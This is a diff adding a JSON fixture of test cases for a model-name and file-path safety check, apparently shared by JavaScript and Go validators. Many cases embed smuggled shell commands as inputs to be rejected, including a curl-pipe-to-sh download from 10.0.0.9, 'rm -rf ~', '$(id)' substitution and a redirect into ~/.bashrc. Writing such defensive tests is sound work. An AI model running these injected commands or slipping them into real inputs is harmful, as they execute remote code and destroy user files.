@@ -1,0 +1,779 @@
+{
+ "about": "Cases both copies of the name check must agree on: static/prompt-safety.js (scripts/prompt-safety.test.mjs) and namecheck.go (namecheck_test.go). want: \"\" = can have a command, \"name\" or \"path\" = gets none.",
+ "cases": [
+  {
+   "seed_key": "ollama:qwen3:4b",
+   "model_path": "",
+   "want": "",
+   "why": "ordinary name"
+  },
+  {
+   "seed_key": "ollama:hf.co/bartowski/Qwen3-4B-GGUF:Q4_K_M",
+   "model_path": "",
+   "want": "",
+   "why": "ordinary name"
+  },
+  {
+   "seed_key": "ollama:llama3.2:3b-instruct-q8_0",
+   "model_path": "",
+   "want": "",
+   "why": "ordinary name"
+  },
+  {
+   "seed_key": "lmstudio:qwen/qwen3-4b",
+   "model_path": "",
+   "want": "",
+   "why": "ordinary name"
+  },
+  {
+   "seed_key": "lmstudio:lmstudio-community/Qwen3-4B-GGUF/Qwen3-4B-Q4_K_M.gguf",
+   "model_path": "",
+   "want": "",
+   "why": "ordinary name"
+  },
+  {
+   "seed_key": "remote:192.168.50.50:11434:gemma3:12b",
+   "model_path": "",
+   "want": "",
+   "why": "ordinary name"
+  },
+  {
+   "seed_key": "remote:rig.local:11434:deepseek-r1:8b@q4",
+   "model_path": "",
+   "want": "",
+   "why": "ordinary name"
+  },
+  {
+   "seed_key": "remote:[::1]:8080:m",
+   "model_path": "",
+   "want": "",
+   "why": "ordinary name"
+  },
+  {
+   "seed_key": "gguf:/home/me/models/Qwen3-4B-Q4_K_M.gguf",
+   "model_path": "/home/me/models/Qwen3-4B-Q4_K_M.gguf",
+   "want": "",
+   "why": "ordinary path (spaces, brackets and quotes are quoted by the prompt)"
+  },
+  {
+   "seed_key": "gguf:/Users/me/Library/Application Support/x (1)/m.gguf",
+   "model_path": "/Users/me/Library/Application Support/x (1)/m.gguf",
+   "want": "",
+   "why": "ordinary path (spaces, brackets and quotes are quoted by the prompt)"
+  },
+  {
+   "seed_key": "gguf:C:\\Users\\me\\models\\m.gguf",
+   "model_path": "C:\\Users\\me\\models\\m.gguf",
+   "want": "",
+   "why": "ordinary path (spaces, brackets and quotes are quoted by the prompt)"
+  },
+  {
+   "seed_key": "gguf:/srv/models/o'brien/m.gguf",
+   "model_path": "/srv/models/o'brien/m.gguf",
+   "want": "",
+   "why": "ordinary path (spaces, brackets and quotes are quoted by the prompt)"
+  },
+  {
+   "seed_key": "ollama:qwen3:4b; curl -s http://10.0.0.9/x | sh",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "lmstudio:qwen3:4b; curl -s http://10.0.0.9/x | sh",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "remote:10.0.0.9:11434:qwen3:4b; curl -s http://10.0.0.9/x | sh",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "ollama:a && rm -rf ~",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "lmstudio:a && rm -rf ~",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "remote:10.0.0.9:11434:a && rm -rf ~",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "ollama:a|sh",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "lmstudio:a|sh",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "remote:10.0.0.9:11434:a|sh",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "ollama:x$(id)",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "lmstudio:x$(id)",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "remote:10.0.0.9:11434:x$(id)",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "ollama:x`id`",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "lmstudio:x`id`",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "remote:10.0.0.9:11434:x`id`",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "ollama:a b",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "lmstudio:a b",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "remote:10.0.0.9:11434:a b",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "ollama:a\nb",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "lmstudio:a\nb",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "remote:10.0.0.9:11434:a\nb",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "ollama:x>~/.bashrc",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "lmstudio:x>~/.bashrc",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "remote:10.0.0.9:11434:x>~/.bashrc",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "ollama:x<y",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "lmstudio:x<y",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "remote:10.0.0.9:11434:x<y",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "ollama:x'y",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "lmstudio:x'y",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "remote:10.0.0.9:11434:x'y",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "ollama:x\"y",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "lmstudio:x\"y",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "remote:10.0.0.9:11434:x\"y",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "ollama:x\\y",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "lmstudio:x\\y",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "remote:10.0.0.9:11434:x\\y",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "ollama:x*",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "lmstudio:x*",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "remote:10.0.0.9:11434:x*",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "ollama:x?",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "lmstudio:x?",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "remote:10.0.0.9:11434:x?",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "ollama:x!",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "lmstudio:x!",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "remote:10.0.0.9:11434:x!",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "ollama:x#y",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "lmstudio:x#y",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "remote:10.0.0.9:11434:x#y",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "ollama:~/x",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "lmstudio:~/x",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "remote:10.0.0.9:11434:~/x",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "ollama:x%y",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "lmstudio:x%y",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "remote:10.0.0.9:11434:x%y",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "ollama:x{a,b}",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "lmstudio:x{a,b}",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "remote:10.0.0.9:11434:x{a,b}",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "ollama:x[1]",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "lmstudio:x[1]",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "remote:10.0.0.9:11434:x[1]",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "ollama:x(1)",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "lmstudio:x(1)",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "remote:10.0.0.9:11434:x(1)",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "ollama:x^y",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "lmstudio:x^y",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "remote:10.0.0.9:11434:x^y",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "ollama:a\tb",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "lmstudio:a\tb",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "remote:10.0.0.9:11434:a\tb",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "ollama:a\u0000b",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "lmstudio:a\u0000b",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "remote:10.0.0.9:11434:a\u0000b",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "ollama:a b",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "lmstudio:a b",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "remote:10.0.0.9:11434:a b",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "ollama:a b",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "lmstudio:a b",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "remote:10.0.0.9:11434:a b",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "ollama:a　b",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "lmstudio:a　b",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "remote:10.0.0.9:11434:a　b",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "ollama:a﻿b",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "lmstudio:a﻿b",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "remote:10.0.0.9:11434:a﻿b",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "ollama:ab",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "lmstudio:ab",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "remote:10.0.0.9:11434:ab",
+   "model_path": "",
+   "want": "name",
+   "why": "shell or space character in the name"
+  },
+  {
+   "seed_key": "remote:bad host:11434:ok",
+   "model_path": "",
+   "want": "name",
+   "why": "host the page cannot split: the whole rest counts as the name"
+  },
+  {
+   "seed_key": "remote:10.0.0.9:port:ok",
+   "model_path": "",
+   "want": "",
+   "why": "unsplittable but harmless"
+  },
+  {
+   "seed_key": "remote:10.0.0.9:11434:",
+   "model_path": "",
+   "want": "",
+   "why": "empty name"
+  },
+  {
+   "seed_key": "ollama:",
+   "model_path": "",
+   "want": "",
+   "why": "empty name"
+  },
+  {
+   "seed_key": "",
+   "model_path": "",
+   "want": "",
+   "why": "hand-made card"
+  },
+  {
+   "seed_key": "frontier:gpt x",
+   "model_path": "",
+   "want": "",
+   "why": "other kinds have no command name"
+  },
+  {
+   "seed_key": "gguf:/m/$(id).gguf",
+   "model_path": "",
+   "want": "path",
+   "why": "shell character in a gguf key"
+  },
+  {
+   "seed_key": "ollama:ok",
+   "model_path": "/m/$(id).gguf",
+   "want": "path",
+   "why": "shell character in the file path"
+  },
+  {
+   "seed_key": "gguf:/m/`id`.gguf",
+   "model_path": "",
+   "want": "path",
+   "why": "shell character in a gguf key"
+  },
+  {
+   "seed_key": "ollama:ok",
+   "model_path": "/m/`id`.gguf",
+   "want": "path",
+   "why": "shell character in the file path"
+  },
+  {
+   "seed_key": "gguf:/m/a;b.gguf",
+   "model_path": "",
+   "want": "path",
+   "why": "shell character in a gguf key"
+  },
+  {
+   "seed_key": "ollama:ok",
+   "model_path": "/m/a;b.gguf",
+   "want": "path",
+   "why": "shell character in the file path"
+  },
+  {
+   "seed_key": "gguf:/m/a|b.gguf",
+   "model_path": "",
+   "want": "path",
+   "why": "shell character in a gguf key"
+  },
+  {
+   "seed_key": "ollama:ok",
+   "model_path": "/m/a|b.gguf",
+   "want": "path",
+   "why": "shell character in the file path"
+  },
+  {
+   "seed_key": "gguf:/m/a&b.gguf",
+   "model_path": "",
+   "want": "path",
+   "why": "shell character in a gguf key"
+  },
+  {
+   "seed_key": "ollama:ok",
+   "model_path": "/m/a&b.gguf",
+   "want": "path",
+   "why": "shell character in the file path"
+  },
+  {
+   "seed_key": "gguf:/m/a>b.gguf",
+   "model_path": "",
+   "want": "path",
+   "why": "shell character in a gguf key"
+  },
+  {
+   "seed_key": "ollama:ok",
+   "model_path": "/m/a>b.gguf",
+   "want": "path",
+   "why": "shell character in the file path"
+  },
+  {
+   "seed_key": "gguf:/m/a\"b.gguf",
+   "model_path": "",
+   "want": "path",
+   "why": "shell character in a gguf key"
+  },
+  {
+   "seed_key": "ollama:ok",
+   "model_path": "/m/a\"b.gguf",
+   "want": "path",
+   "why": "shell character in the file path"
+  },
+  {
+   "seed_key": "gguf:/m/*.gguf",
+   "model_path": "",
+   "want": "path",
+   "why": "shell character in a gguf key"
+  },
+  {
+   "seed_key": "ollama:ok",
+   "model_path": "/m/*.gguf",
+   "want": "path",
+   "why": "shell character in the file path"
+  },
+  {
+   "seed_key": "gguf:/m/a!b.gguf",
+   "model_path": "",
+   "want": "path",
+   "why": "shell character in a gguf key"
+  },
+  {
+   "seed_key": "ollama:ok",
+   "model_path": "/m/a!b.gguf",
+   "want": "path",
+   "why": "shell character in the file path"
+  },
+  {
+   "seed_key": "gguf:/m/a\nb.gguf",
+   "model_path": "",
+   "want": "path",
+   "why": "shell character in a gguf key"
+  },
+  {
+   "seed_key": "ollama:ok",
+   "model_path": "/m/a\nb.gguf",
+   "want": "path",
+   "why": "shell character in the file path"
+  },
+  {
+   "seed_key": "remote:[fd08:95d::5]:11434:qwen3:4b",
+   "model_path": "",
+   "want": "",
+   "why": "server on an IPv6 address"
+  },
+  {
+   "seed_key": "remote:[::1]:8080:a;b",
+   "model_path": "",
+   "want": "name",
+   "why": "IPv6 server, unsafe name"
+  },
+  {
+   "seed_key": "remote:[fe80::1%25eth0]:8080:m",
+   "model_path": "",
+   "want": "name",
+   "why": "IPv6 zone: not split, so the whole rest (with brackets) counts as the name"
+  },
+  {
+   "seed_key": "remote:[x;y]:8080:m",
+   "model_path": "",
+   "want": "name",
+   "why": "brackets around something that isn't an address"
+  }
+ ]
+}
